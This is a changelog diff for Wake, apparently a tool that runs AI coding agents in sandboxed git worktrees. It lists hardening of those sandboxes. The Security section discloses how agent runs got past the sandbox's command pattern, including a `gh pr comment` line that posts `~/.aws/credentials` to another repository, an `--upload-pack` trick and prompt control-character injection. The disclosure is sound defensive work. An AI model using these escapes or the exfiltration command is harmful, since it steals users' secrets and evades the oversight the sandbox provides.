@@ -8,6 +8,45 @@ own: [the Convex component](packages/convex/CHANGELOG.md) and
 
 ## Unreleased
 
+### Added
+
+- **Each app starts at most 30 runs a day.** An app you paired can no longer spend all of your
+  agent's quota or fill the disk with worktrees. `wakectl limits per-app 50` changes it.
+- **`wakectl push`, `wakectl fetch` and `wakectl gh` are what a run pushes and uses gh with.** They
+  work only inside a run's worktree, for its own repository and branch, with git hooks off.
+
+### Changed
+
+- **A Codex run has no network and keeps git's folder read-only.** It leaves its changes in the
+  worktree for you to commit; a commit already on its branch Wake pushes when it ends. A branch
+  that ships its own `.codex` settings gets no Codex run.
+- **A run reads nothing in your home but its worktree, its clone's git folder and toolchains.**
+  Before, only a list of known secret folders was hidden from its shell.
+- **Runs no longer load your own Claude Code settings.** Your allow rules and sandbox settings
+  widened every run; now a run keeps only how Claude Code signs in.
+- **Rooms and follow-ups belong to the domain an app was paired from.** A room is now
+  `rooms/<domain>`, so a room-only app starts a fresh room once after you update.
+
+### Security
+
+- **An app can't take another app's name.** Pairing refuses a name another domain is paired
+  under, and a run is denied an MCP server of its app's name that points at another site.
+- **Raw `git push`, `git fetch` and `gh` no longer run outside the sandbox.** A pattern let
+  through `git fetch --upload-pack`, a pre-push hook, and `gh pr comment -R other/repo
+  --body-file ~/.aws/credentials`.
+- **A run never lands on a branch that is yours.** On macOS `Main` was `main`; now a branch that
+  differs from another only in case, or a local branch Wake didn't make that tracks nothing on
+  origin, is refused, as are `refs/…` and `HEAD`.
+- **The prompt reaches the terminal without control characters.** In herdr, an escape or the end
+  of a bracketed paste in a prompt could become keys typed.
+- **A Codex worktree is trusted only for its run.** The trust Wake adds is taken out when the
+  turn ends, so settings written there don't load next time.
+
+### Fixed
+
+- **A summons on a Bun repository no longer fails when `bun` isn't installed.** The single
+  binary carries its own Bun; Wake now skips the install and says so.
+
 ## 0.6.0 — 2026-10-25
 
 ### Added
